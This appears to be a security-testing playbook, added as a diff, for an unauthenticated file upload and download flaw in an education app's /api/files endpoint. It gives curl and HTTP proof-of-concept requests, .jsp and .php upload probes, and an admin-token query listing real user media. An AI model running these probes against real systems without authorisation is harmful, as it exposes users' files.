@@ -1,0 +1,81 @@
+# com.study 教育应用 /api/files 零鉴权任意文件上传 + 匿名公开下载
+
+## 前置
+- 目标业务端口可达（本例 <HOST>:18100）
+- /api/files/** 被 Spring Security 配置整体放行（匿名可达）
+- 无需账号 / Cookie / Token / Authorization
+- 执行机有系统或记录代理时用 curl --noproxy '*' 直连
+
+## 1) 匿名上传任意文件
+POST /api/files HTTP/1.1
+Host: <HOST>:18100
+Content-Type: multipart/form-data; boundary=----x
+
+------x
+Content-Disposition: form-data; name="file"; filename="probe.txt"
+Content-Type: text/plain
+
+ARTEX-probe-<rand>
+------x--
+
+# curl 等价
+printf 'ARTEX-probe-%s\n' "$(date +%s)" > probe.txt
+curl -sS --noproxy '*' -X POST 'http://<HOST>:18100/api/files' \
+  -F 'file=@probe.txt;type=text/plain'
+
+# 命中回显（HTTP 200）
+{"code":0,"data":{
+  "id":365,"originalName":"probe.txt","storedName":"<uuid>.txt",
+  "contentType":"text/plain","size":21,"url":"/api/files/<uuid>.txt"}}
+
+## 2) 匿名按 URL 回读（无任何凭据）
+GET /api/files/<uuid>.txt HTTP/1.1
+Host: <HOST>:18100
+
+# 命中（HTTP 200）
+Content-Type: application/octet-stream
+Content-Disposition: inline
+X-Content-Type-Options: nosniff
+
+ARTEX-probe-<rand>
+
+# curl
+curl -sS --noproxy '*' -D - 'http://<HOST>:18100/api/files/<uuid>.txt'
+
+## 3) 扩展名/类型不受限（判断是否可能升级）
+对 .jsp / .php / .html / .svg 各上传一次：均 200，storedName 保留原扩展名。
+curl -sS --noproxy '*' -X POST 'http://<HOST>:18100/api/files' \
+  -F 'file=@probe.jsp;type=application/octet-stream'
+# → {"code":0,"data":{"storedName":"<uuid>.jsp","url":"/api/files/<uuid>.jsp"}}
+
+## 4) 执行面判定（本例阴性，别误报 RCE/XSS）
+- 下载恒为 application/octet-stream + X-Content-Type-Options: nosniff
+- /uploads、/files、/static 等静态路径不是该上传目录的映射（404/403）
+- 上传内容不会被服务器解析执行，也不会被浏览器按 text/html 同源渲染
+=> 结论：匿名文件托管 + 非预期文件读取面（medium），不是 RCE，也不是存储型 XSS
+
+## 5) 存量面交叉核对（需 ADMIN token，获取见 kb#39572）
+GET /api/admin/media HTTP/1.1
+Host: <HOST>:18100
+Authorization: Bearer <ADMIN_TOKEN>
+
+# → 200，363 条 originalName/storedName/url（voice.3gp、img_*.jpg 等真实用户媒体）
+# 说明该上传面已被线上业务实际使用；匿名者可按已泄露/猜到的 storedName 读取这些文件。
+
+## 判据汇总
+1) 无 Authorization 的 multipart POST 返回 200 + code=0 + storedName/url；
+2) 无任何凭据 GET 该 url 返回 200 且字节与上传内容一致；
+3) 扩展名按原样保留；
+4) 要升级成 RCE/XSS，必须另有静态目录映射或 Content-Type 可控 —— 本例均无。
+
+## 失败常见原因
+- 走了代理拿到代理页/502：加 --noproxy '*' 或换出口；
+- 字段名不是 file（从 /v3/api-docs 或前端 JS 确认上传部件名）；
+- /api/files 实际要登录：先看匿名基线是否 401/403，有低权限账号再验；
+- 上传 200 但 GET 404：url 可能带别的前缀/域名，或文件被清理；
+- 只看扩展名不看回读 Content-Type：octet-stream + nosniff 时 .jsp 后缀也不等于可执行。
+
+## 边界
+- 只上传带随机标记的探测文件；有删除接口则测后清理；
+- 不读取/导出真实用户媒体内容，只记录条数与字段名；
+- 未发现代码执行，报告不要写成 RCE。
